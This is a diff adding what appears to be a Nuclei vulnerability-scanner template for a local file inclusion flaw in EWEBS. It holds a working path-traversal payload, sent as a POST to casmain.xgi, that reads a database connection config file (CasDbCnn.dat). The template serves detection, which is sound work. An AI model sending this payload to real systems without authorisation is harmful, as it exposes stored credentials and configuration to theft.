@@ -1,0 +1,24 @@
+id: ewebs-arbitrary-file-reading
+info:
+  name: EWEBS - Local File Inclusion
+  severity: high
+  tags:
+  - ewebs
+  - lfi
+  - vuln
+requests:
+- method: POST
+  path:
+  - '{{BaseURL}}/casmain.xgi'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '[Edition]'
+    - '[LocalInfo]'
+  - type: status
+    status:
+    - 200
+  body: Language_S=../../Data/CONFIG/CasDbCnn.dat
